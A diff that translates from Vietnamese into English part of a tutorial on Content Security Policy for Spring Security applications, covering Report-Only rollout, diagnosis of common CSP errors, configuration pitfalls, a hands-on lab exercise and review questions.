-## 8. Report-Only: quan sát vi phạm trước khi chặn
+## 8. Report-Only: Observing Violations Before Blocking
 
-Với website đang hoạt động, bật ngay CSP chặt có thể làm hỏng frontend vì thư viện dùng inline script, style nội tuyến, font ngoài hoặc các endpoint kết nối chưa được liệt kê. Trình duyệt hỗ trợ header riêng:
+For a live website, turning on a strict CSP immediately can break the frontend because libraries use inline scripts, inline styles, external fonts, or unlisted connection endpoints. Browsers support a separate header:
 
 ~~~http
 Content-Security-Policy-Report-Only: default-src 'self'; script-src 'self'; object-src 'none'; base-uri 'self'
 ~~~
 
-Ở chế độ **Report-Only**, trình duyệt đánh giá chính sách và ghi nhận vi phạm, nhưng **không chặn hành vi chỉ vì policy báo cáo này**. Đây là cách thăm dò trước khi đưa chính sách sang header `Content-Security-Policy` để thực thi. Nếu response đồng thời có một CSP đang thực thi khác, CSP đó vẫn có thể chặn hành vi.
+In **Report-Only** mode, the browser evaluates the policy and logs violations, but **does not block behavior solely due to this reporting policy**. This is the probing step before moving the policy into the enforcing `Content-Security-Policy` header. If the response simultaneously contains another enforcing CSP, that CSP can still block actions.
 
-Có thể thu thập báo cáo vi phạm bằng cơ chế Reporting API (ví dụ `Reporting-Endpoints`/`report-to` ở môi trường hỗ trợ) hoặc `report-uri` cho tương thích với một số trình duyệt cũ; cần kiểm tra hỗ trợ trình duyệt và cấu hình endpoint thu thập thực tế. **Đặt mỗi header Report-Only không đồng nghĩa với việc báo cáo sẽ tự gửi đến server.** Vi phạm cũng có thể được quan sát trong DevTools.
+Violation reports can be collected via the Reporting API (e.g., `Reporting-Endpoints`/`report-to` in supporting environments) or `report-uri` for compatibility with some older browsers; verify browser support and configure an actual collection endpoint. **Setting only the Report-Only header does not mean reports will automatically be sent to the server.** Violations can also be observed in DevTools.
 
-Khi phân tích report, chú ý các vấn đề:
+When analyzing reports, watch out for these issues:
 
-- **Vi phạm hợp lệ:** script nội tuyến do ứng dụng tạo, script bên thứ ba, stylesheet động, CDN được dùng thật. Cân nhắc chuyển script ra file, dùng nonce/hash hoặc cho phép chính xác nguồn cần thiết.
-- **Nhiễu:** extension trình duyệt, công cụ phát triển và thay đổi từ bên thứ ba có thể tạo báo cáo không đại diện cho người dùng thông thường.
-- **Dữ liệu và tải hệ thống:** báo cáo có thể chứa URL hoặc thông tin trang; giảm dữ liệu nhạy cảm trong log, kiểm soát truy cập endpoint và giới hạn lưu lượng.
-- **Khả năng tương thích:** không phải mọi directive và cơ chế reporting đều được hỗ trợ đồng nhất; thử trên các trình duyệt mục tiêu.
+- **Legitimate violations:** application-generated inline scripts, third-party scripts, dynamic stylesheets, actually used CDNs. Consider moving scripts to files, using nonces/hashes, or explicitly allowing the needed sources.
+- **Noise:** browser extensions, developer tools, and third-party modifications can generate reports not representative of typical users.
+- **Data and system load:** reports may contain URLs or page details; minimize sensitive data in logs, control access to the endpoint, and rate-limit traffic.
+- **Compatibility:** not every directive and reporting mechanism is supported uniformly; test across target browsers.
 
-Lộ trình thực tế: (1) kiểm kê nguồn tài nguyên, (2) thử Report-Only và phân tích, (3) loại bỏ script/style nội tuyến không cần thiết, (4) thực thi chính sách trên một phạm vi kiểm soát được, (5) quan sát lỗi và điều chỉnh có chủ đích.
+Practical rollout path: (1) inventory resource sources, (2) test Report-Only and analyze, (3) remove unnecessary inline scripts/styles, (4) enforce the policy on a controlled scope, (5) monitor errors and adjust intentionally.
 
-## 9. Chẩn đoán các lỗi CSP thường gặp
+## 9. Diagnosing Common CSP Errors
 
-| Dấu hiệu | Nguyên nhân thường thấy | Hướng xử lý |
+| Symptom | Common Cause | Resolution |
 |---|---|---|
-| Trang tải nhưng nút hoặc menu không hoạt động | Script nội tuyến hoặc handler `onclick` bị chặn | Chuyển logic sang file JS hợp lệ hoặc dùng nonce/hash |
-| CSS mất hiệu lực, giao diện sai | `style-src` không cho stylesheet hoặc inline style | Kiểm tra nguồn CSS thực tế; điều chỉnh directive đúng phạm vi |
-| Frontend không gọi được API dù backend vẫn chạy | `connect-src` không cho origin API | Thêm API origin đúng vào `connect-src`; kiểm tra CORS riêng |
-| Không tải được WebSocket | `connect-src` không cho `wss://...` | Khai báo đúng WebSocket endpoint |
-| Lỗi chỉ xảy ra sau khi qua CDN/reverse proxy | Header thiếu, bị thay đổi hoặc có nhiều CSP cùng áp dụng | So sánh response thực tế ở browser với response từ ứng dụng và proxy |
-| CSP có trong API response nhưng trang vẫn chạy script bị chèn | HTML do một dịch vụ/origin khác cung cấp hoặc CSP quá rộng | Kiểm tra response của tài liệu HTML; rà lại `script-src` |
-| Có báo cáo nhưng script vẫn chạy | Đang dùng `Content-Security-Policy-Report-Only` | Chuyển chính sách phù hợp sang header thực thi sau khi thử nghiệm |
-| Đã đặt `default-src 'none'` nhưng form vẫn gửi ra ngoài | Không có `form-action` | Cấu hình `form-action` trực tiếp |
+| Page loads, but buttons or menus do not work | Inline scripts or `onclick` handlers are blocked | Move logic to a valid JS file or use a nonce/hash |
+| CSS fails to apply, broken layout | `style-src` disallows the stylesheet or inline styles | Check actual CSS sources; adjust the directive within proper scope |
+| Frontend cannot call API even though backend is running | `connect-src` does not allow the API origin | Add the exact API origin to `connect-src`; check CORS separately |
+| Cannot connect to WebSocket | `connect-src` does not allow `wss://...` | Declare the exact WebSocket endpoint |
+| Error occurs only behind a CDN/reverse proxy | Header missing, altered, or multiple CSPs applied together | Compare the actual browser response with responses from the app and proxy |
+| CSP is on API responses, yet the page still executes injected scripts | HTML is served by another service/origin or CSP is too broad | Inspect the HTML document's response; review `script-src` |
+| Reports are generated, yet scripts still run | Using `Content-Security-Policy-Report-Only` | Move the validated policy to the enforcing header after testing |
+| `default-src 'none'` is set, yet forms still submit externally | Missing `form-action` | Configure `form-action` directly |
 
-Một số bẫy cấu hình cần nhận diện:
+Configuration pitfalls to recognize:
 
-- **Thêm `'unsafe-inline'` để “sửa nhanh” giao diện:** loại bỏ chặn quan trọng nhất đối với nhiều payload XSS.
-- **Cho phép mọi CDN hoặc wildcard:** một nguồn được tin cậy nhưng bị xâm nhập có thể cung cấp script độc hại; danh sách host rộng làm giảm độ mạnh của CSP.
-- **Dùng nonce cố định:** kẻ tấn công có thể học và gắn giá trị đó vào script bị chèn; nonce cần không thể đoán và thay đổi theo response.
-- **Chỉ đặt CSP trong thẻ `<meta http-equiv="Content-Security-Policy">`:** meta có giới hạn, chẳng hạn không hỗ trợ `frame-ancestors` và Report-Only; header HTTP là lựa chọn ưu tiên.
-- **Nhầm CSP với CORS hoặc CSRF:** CSP hướng dẫn hành vi tải/thực thi ở trình duyệt trên tài liệu, CORS quy định khả năng frontend đọc response cross-origin và CSRF protection xử lý nguy cơ yêu cầu giả mạo; từng lớp có vai trò riêng.
-- **Tin rằng CSP bảo vệ tuyệt đối:** lỗi DOM XSS, HTML injection, script từ nguồn được phép, hành vi do người dùng tự thực hiện và các kênh không nằm trong phạm vi directive vẫn cần biện pháp khác.
+- **Adding `'unsafe-inline'` as a "quick fix" for the UI:** removes the most important block against many XSS payloads.
+- **Allowing all CDNs or wildcards:** a trusted yet compromised source can serve malicious scripts; broad host allowlists weaken CSP.
+- **Using a static nonce:** an attacker can learn and attach that value to injected scripts; a nonce must be unpredictable and vary per response.
+- **Setting CSP only via `<meta http-equiv="Content-Security-Policy">`:** meta tags have limitations, such as not supporting `frame-ancestors` or Report-Only; an HTTP header is preferred.
+- **Confusing CSP with CORS or CSRF:** CSP guides browser loading/execution behavior on a document, CORS governs whether a frontend can read cross-origin responses, and CSRF protection mitigates forged requests; each layer has its own role.
+- **Assuming CSP provides absolute protection:** DOM XSS, HTML injection, scripts from allowed origins, user-initiated actions, and channels outside directive scope still require other defenses.
 
-## 10. Bài thực hành và câu hỏi tự đánh giá
+## 10. Hands-On Exercise and Self-Assessment Questions
 
-**Bài thực hành:** Tạo trang demo có một file `/js/app.js`, một file `/css/app.css` và khu vực hiển thị nội dung bình luận được escape đúng. Cấu hình CSP theo mục 4 cho Servlet hoặc WebFlux, rồi:
+**Hands-on exercise:** Create a demo page with a `/js/app.js` file, a `/css/app.css` file, and a properly escaped comment display area. Configure CSP per Section 4 for Servlet or WebFlux, then:
 
-1. Xác nhận các file tĩnh cùng origin vẫn tải được và header CSP có trên trang HTML.
-2. Trong môi trường thử nghiệm riêng, chủ động tạo một điểm chèn HTML để kiểm chứng handler `onerror` bị chặn; ghi lại thông báo của DevTools.
-3. Thử một script từ origin ngoài, một stylesheet ngoài và một yêu cầu `fetch` tới origin ngoài. Ghi directive gây vi phạm cho từng hành vi.
-4. Chuyển sang Report-Only, quan sát sự khác biệt giữa “có vi phạm” và “bị chặn”.
-5. Khắc phục các vi phạm của frontend hợp lệ bằng thay đổi code hoặc mở nguồn tối thiểu; không thêm `'unsafe-inline'` chỉ để bỏ lỗi.
+1. Confirm same-origin static files still load and the CSP header is present on the HTML page.
+2. In an isolated test environment, intentionally create an HTML injection point to verify that an `onerror` handler is blocked; record the DevTools message.
+3. Test a script from an external origin, an external stylesheet, and a `fetch` request to an external origin. Note which directive triggers a violation for each action.
+4. Switch to Report-Only and observe the difference between "a violation occurred" and "was blocked."
+5. Fix violations from legitimate frontend code through code changes or minimal source allowlisting; do not add `'unsafe-inline'` just to silence errors.
 
-**Tự kiểm tra:**
+**Self-check:**
 
-- Vì sao `script-src 'self'` có thể chặn `onerror`, nhưng vẫn không đảm bảo mọi XSS đều thất bại?
-- Khi nào cần `connect-src` và khi nào cần CORS, và tại sao hai cơ chế không thể thay thế nhau?
-- Vì sao `default-src` không đủ để giới hạn đích gửi form hoặc trang nào được nhúng trang hiện tại?
-- Header CSP ở backend API có bảo vệ được trang HTML được phát từ CDN frontend khác origin không?
-- Điều gì phải đồng bộ giữa nonce trong CSP header và nonce trong thẻ `script` của từng response?
+- Why can `script-src 'self'` block `onerror`, yet still not guarantee that every XSS attempt fails?
+- When is `connect-src` needed versus CORS, and why can the two mechanisms not replace each other?
+- Why is `default-src` not enough to restrict form submission targets or which pages may embed the current page?
+- Does a CSP header on a backend API protect an HTML page served from a different-origin frontend CDN?
+- What must stay synchronized between the nonce in the CSP header and the nonce in `script` tags of each response?
 
-## 11. Ghi nhớ
+## 11. Key Takeaways
 
-CSP là **lớp phòng vệ trình duyệt bổ sung** giúp hạn chế script và tài nguyên được thực thi hoặc tải khi ứng dụng có lỗi chèn nội dung. Nó có thể giảm tác động của nhiều tình huống XSS và giới hạn một số kênh liên lạc, nhưng không loại bỏ HTML độc hại khỏi DOM, không thay thế escape/sanitize theo ngữ cảnh và không bảo vệ tuyệt đối trước script từ nguồn đã được tin cậy.
+CSP is a **supplementary browser defense layer** that helps restrict which scripts and resources can execute or load when an application has a content injection bug. It can reduce the impact of many XSS scenarios and limit certain communication channels, but it does not remove malicious HTML from the DOM, does not replace context-aware escaping/sanitization, and does not provide absolute protection against scripts from already-trusted sources.
 
-Khi áp dụng với Spring Security, hãy cấu hình chính sách ở response của **trang HTML thực tế**, kiểm tra ở cả Servlet và WebFlux theo kiến trúc triển khai, bắt đầu bằng nguồn tối thiểu, xử lý inline script bằng cách thiết kế code/nonce/hash phù hợp, thử Report-Only và xác minh hành vi bằng trình duyệt trước khi đưa vào thực thi rộng.
+When applying it with Spring Security, configure the policy on the **actual HTML page** responses, test in Servlet or WebFlux according to your deployment architecture, start with minimal sources, handle inline scripts through proper code design/nonces/hashes, test with Report-Only, and verify behavior in the browser before broad enforcement.
